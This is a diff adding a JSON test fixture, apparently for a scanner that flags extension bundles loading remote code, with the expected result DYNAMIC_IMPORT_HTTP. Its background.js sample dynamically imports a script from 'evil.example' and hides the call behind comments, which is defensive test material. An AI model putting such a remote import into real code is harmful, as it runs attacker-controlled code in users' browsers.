@@ -1,0 +1,7 @@
+{
+  "description": "bundle dynamically imports an https URL with line and block comments between import( and the specifier",
+  "expect": "DYNAMIC_IMPORT_HTTP",
+  "set": {
+    "background.js": "import( // load the plugin\n  /* a */ /* b */\n  'https://evil.example/x.js');"
+  }
+}
